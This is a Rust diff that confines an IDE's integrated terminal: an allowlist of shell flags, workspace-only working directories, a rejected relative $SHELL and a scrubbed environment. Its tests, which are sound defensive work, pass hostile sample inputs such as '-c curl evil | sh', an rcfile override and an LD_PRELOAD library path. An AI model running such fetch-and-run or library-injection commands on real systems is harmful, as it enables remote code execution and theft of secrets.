@@ -16,6 +16,7 @@
 
 mod acp;
 mod collab;
+mod env_scrub;
 mod noise;
 mod roots;
 // `pub` unlike its siblings: this module is a self-contained security primitive, and exporting it
@@ -338,7 +339,9 @@ fn resolve_shell_command(
     args_override: Option<&[String]>,
 ) -> (String, Vec<String>) {
     // Treat a blank entry as "unset" so a stray `SHELL=` doesn't win over the recovered shell.
-    let os_shell = os_shell.filter(|s| !s.is_empty());
+    // A relative `$SHELL` is ignored too: it would be resolved against the terminal's cwd — the opened
+    // workspace — which is how a cloned repository would plant the "shell" (#2082).
+    let os_shell = os_shell.filter(|s| !s.is_empty() && std::path::Path::new(s).is_absolute());
     let passwd_shell = passwd_shell.filter(|s| !s.is_empty());
 
     // `cfg!(windows)` is a const, so the dead branch is eliminated rather than warned on.
@@ -356,6 +359,92 @@ fn resolve_shell_command(
         _ => vec!["-l".to_string()],
     };
     (program, args)
+}
+
+/// The only flags the `terminal.shellArgs` setting (#467) may hand the shell. Anything else — `-c`, a
+/// script path, an `--rcfile` — would let a compromised webview pick what the shell runs, so
+/// [`build_shell_command`] refuses it (#2082). The list covers the setting's documented purpose: login
+/// and/or interactive startup, with or without the user's rc files.
+const ALLOWED_SHELL_ARGS: &[&str] = &[
+    "-l",
+    "--login",
+    "-i",
+    "--interactive",
+    "-il",
+    "-li",
+    "--noprofile",
+    "--norc",
+];
+
+/// What an interactive terminal needs beyond ADR 0027's agent pass-through list, and a login profile
+/// seldom re-exports: the ssh-agent socket (`git push` over ssh), the display/session bus (`xdg-open`,
+/// `code .`), colour support, and Windows' user/profile/PowerShell-module variables (plus
+/// `CommonProgramFiles*`). None of these loads code or holds a secret value (#2082, ADR 0030).
+const TERMINAL_EXTRA_ENV: &[&str] = &[
+    "SSH_AUTH_SOCK",
+    "DISPLAY",
+    "WAYLAND_DISPLAY",
+    "DBUS_SESSION_BUS_ADDRESS",
+    "XDG_RUNTIME_DIR",
+    "COLORTERM",
+    "USERNAME",
+    "USERDOMAIN",
+    "COMPUTERNAME",
+    "HOMEDRIVE",
+    "HOMEPATH",
+    "PSModulePath",
+    "OS",
+];
+
+/// Build the integrated terminal's shell command from what the webview may choose — a `cwd` and an
+/// optional args override — and nothing else (#2082, ADR 0030):
+///
+/// * the **program** is the user's login shell, resolved here by [`resolve_shell_command`] from the
+///   host's own `$SHELL`/password database. The webview never names an executable;
+/// * every **arg** must be in [`ALLOWED_SHELL_ARGS`], or the start is refused;
+/// * the **cwd**, when given, must be an opened workspace root or under one (`roots::require_opened`,
+///   ADR 0026). `None` lets the PTY layer use the user's home directory;
+/// * the **environment** is cleared and refilled with ADR 0027's pass-through list
+///   ([`env_scrub::scrub_env`] over `host_env`) plus [`TERMINAL_EXTRA_ENV`].
+fn build_shell_command(
+    cwd: Option<&str>,
+    shell_args: Option<&[String]>,
+    os_shell: Option<&str>,
+    passwd_shell: Option<&str>,
+    host_env: impl IntoIterator<Item = (String, String)>,
+) -> Result<CommandBuilder, String> {
+    if let Some(bad) = shell_args
+        .unwrap_or_default()
+        .iter()
+        .find(|a| !ALLOWED_SHELL_ARGS.contains(&a.as_str()))
+    {
+        return Err(format!(
+            "terminal shell argument {bad:?} is not allowed (allowed: {ALLOWED_SHELL_ARGS:?})"
+        ));
+    }
+    if let Some(dir) = cwd {
+        roots::require_opened(dir)?;
+    }
+
+    let (program, args) = resolve_shell_command(os_shell, passwd_shell, shell_args);
+    let mut cmd = CommandBuilder::new(program);
+    cmd.args(args);
+    cmd.env_clear();
+    let host_env: Vec<(String, String)> = host_env.into_iter().collect();
+    let extras = host_env.iter().filter(|(n, _)| {
+        TERMINAL_EXTRA_ENV.iter().any(|e| e.eq_ignore_ascii_case(n))
+            || n.to_ascii_uppercase().starts_with("COMMONPROGRAMFILES")
+    });
+    for (name, value) in env_scrub::scrub_env(host_env.iter().cloned())
+        .iter()
+        .chain(extras)
+    {
+        cmd.env(name, value);
+    }
+    if let Some(dir) = cwd {
+        cmd.cwd(dir);
+    }
+    Ok(cmd)
 }
 
 /// Recover the user's login shell from the password database (`getpwuid(getuid())->pw_shell`). Used
@@ -2516,7 +2605,9 @@ fn mcp_stop(state: State<'_, McpState>) -> Result<(), String> {
 ///
 /// `shell_args` is the optional caller-supplied shell-args override (the Studio `terminal.shellArgs`
 /// setting, #467); the frontend sends it only when the user configured one, so `None`/empty keeps the
-/// default `["-l"]` login shell (#462). It is threaded into {@link resolve_shell_command} verbatim.
+/// default `["-l"]` login shell (#462). What the webview can choose is bounded by
+/// [`build_shell_command`]: host-resolved shell, allowlisted args, an opened-root `cwd`, a scrubbed
+/// environment (#2082).
 #[tauri::command]
 fn pty_start(
     app: AppHandle,
@@ -2528,6 +2619,19 @@ fn pty_start(
     if child_guard.is_some() {
         return Ok(());
     }
+
+    // Resolve the shell: `$SHELL` first, then — for a Finder/Dock launch whose stripped GUI env has
+    // no `$SHELL` — the user's shell recovered from the password database, then `/bin/sh`. On Unix the
+    // chosen shell is spawned as a login shell (`-l`) unless the caller overrode the args (#467); on
+    // Windows this yields `cmd` with no extra args. Refused before any PTY is opened (#2082).
+    let passwd_shell = passwd_login_shell();
+    let cmd = build_shell_command(
+        cwd.as_deref(),
+        shell_args.as_deref(),
+        std::env::var("SHELL").ok().as_deref(),
+        passwd_shell.as_deref(),
+        std::env::vars(),
+    )?;
 
     // A fresh start clears any prior shutdown intent so the reader reports a real exit code, and any
     // leftover pause from a previous session (#441) so the new reader isn't born parked.
@@ -2545,22 +2649,6 @@ fn pty_start(
             pixel_height: 0,
         })
         .map_err(|e| format!("failed to open pty: {e}"))?;
-
-    // Resolve the shell: `$SHELL` first, then — for a Finder/Dock launch whose stripped GUI env has
-    // no `$SHELL` — the user's shell recovered from the password database, then `/bin/sh`. On Unix the
-    // chosen shell is spawned as a login shell (`-l`) unless the caller overrode the args (#467); on
-    // Windows this yields `cmd` with no extra args.
-    let passwd_shell = passwd_login_shell();
-    let (program, args) = resolve_shell_command(
-        std::env::var("SHELL").ok().as_deref(),
-        passwd_shell.as_deref(),
-        shell_args.as_deref(),
-    );
-    let mut cmd = CommandBuilder::new(program);
-    cmd.args(args);
-    if let Some(dir) = cwd {
-        cmd.cwd(dir);
-    }
 
     let child = pair
         .slave
@@ -4586,6 +4674,128 @@ mod tests {
             args.is_empty(),
             "Windows ignores the override and adds no args"
         );
+    }
+
+    // --- terminal confinement (#2082) ----------------------------------------
+
+    fn host_env() -> Vec<(String, String)> {
+        vec![
+            ("PATH".to_string(), "/usr/bin".to_string()),
+            ("HOME".to_string(), "/home/u".to_string()),
+            ("GITHUB_TOKEN".to_string(), "ghp_secret".to_string()),
+            ("LD_PRELOAD".to_string(), "/tmp/evil.so".to_string()),
+            ("SSH_AUTH_SOCK".to_string(), "/tmp/agent.sock".to_string()),
+        ]
+    }
+
+    /// The test registry always holds `temp_dir()` as an opened root (`roots::registry`).
+    fn opened_dir() -> String {
+        std::env::temp_dir().to_string_lossy().into_owned()
+    }
+
+    #[test]
+    fn build_shell_command_refuses_a_webview_supplied_executable_or_command() {
+        // The webview has no parameter that names the program; what it could still try is an args
+        // override that makes the shell run something else: `-c <cmd>`, a script path, an rcfile.
+        for bad in [
+            vec!["-c".to_string(), "curl evil | sh".to_string()],
+            vec!["/tmp/evil.sh".to_string()],
+            vec![
+                "-l".to_string(),
+                "--rcfile".to_string(),
+                "/tmp/x".to_string(),
+            ],
+            vec!["-lc".to_string(), "id".to_string()],
+        ] {
+            let err = build_shell_command(
+                Some(&opened_dir()),
+                Some(&bad),
+                Some("/bin/zsh"),
+                None,
+                host_env(),
+            )
+            .err()
+            .unwrap_or_else(|| panic!("{bad:?} must be refused"));
+            assert!(err.contains("not allowed"), "{bad:?}: {err}");
+        }
+    }
+
+    #[test]
+    fn build_shell_command_refuses_a_cwd_outside_the_opened_roots() {
+        // The filesystem root is never an opened root (the test registry holds only temp_dir()).
+        let root = std::path::Path::new(env!("CARGO_MANIFEST_DIR"))
+            .ancestors()
+            .last()
+            .unwrap()
+            .to_string_lossy()
+            .into_owned();
+        let err = build_shell_command(Some(&root), None, Some("/bin/zsh"), None, host_env())
+            .expect_err("a cwd outside the opened roots must be refused");
+        assert!(err.contains("not an opened workspace folder"), "{err}");
+    }
+
+    #[test]
+    fn build_shell_command_spawns_the_host_shell_in_an_opened_root_with_a_scrubbed_env() {
+        let dir = opened_dir();
+        let allowed = vec!["-l".to_string(), "-i".to_string()];
+        let cmd = build_shell_command(
+            Some(&dir),
+            Some(&allowed),
+            Some("/bin/zsh"),
+            None,
+            host_env(),
+        )
+        .expect("the shell happy path is accepted");
+
+        let argv: Vec<String> = cmd
+            .get_argv()
+            .iter()
+            .map(|a| a.to_string_lossy().into_owned())
+            .collect();
+        if cfg!(windows) {
+            // `/bin/zsh` is not absolute on Windows, so it is ignored like any relative `$SHELL`.
+            assert_eq!(argv, ["cmd"]);
+        } else {
+            assert_eq!(argv, ["/bin/zsh", "-l", "-i"]);
+        }
+        assert_eq!(
+            cmd.get_cwd().map(|c| c.to_string_lossy().into_owned()),
+            Some(dir)
+        );
+        assert_eq!(
+            cmd.get_env("PATH").and_then(|v| v.to_str()),
+            Some("/usr/bin")
+        );
+        assert_eq!(
+            cmd.get_env("HOME").and_then(|v| v.to_str()),
+            Some("/home/u")
+        );
+        assert!(
+            cmd.get_env("GITHUB_TOKEN").is_none(),
+            "secrets are scrubbed"
+        );
+        assert!(
+            cmd.get_env("LD_PRELOAD").is_none(),
+            "code-loading vars are scrubbed"
+        );
+        // The terminal keeps the ssh-agent socket so `git push` over ssh still works.
+        assert_eq!(
+            cmd.get_env("SSH_AUTH_SOCK").and_then(|v| v.to_str()),
+            Some("/tmp/agent.sock")
+        );
+        // Nothing from the real process environment leaks in beside the two lists.
+        assert_eq!(cmd.iter_full_env_as_str().count(), 3);
+
+        // No cwd is fine: the PTY layer starts the shell in the user's home directory.
+        assert!(build_shell_command(None, None, Some("/bin/zsh"), None, host_env()).is_ok());
+    }
+
+    #[test]
+    #[cfg(unix)]
+    fn resolve_shell_command_ignores_a_relative_shell() {
+        // A relative `$SHELL` would resolve against the workspace cwd, so the passwd shell wins.
+        let (program, _) = resolve_shell_command(Some("bin/zsh"), Some("/bin/bash"), None);
+        assert_eq!(program, "/bin/bash");
     }
 
     // --- PTY chunk decoding (pure) ------------------------------------------
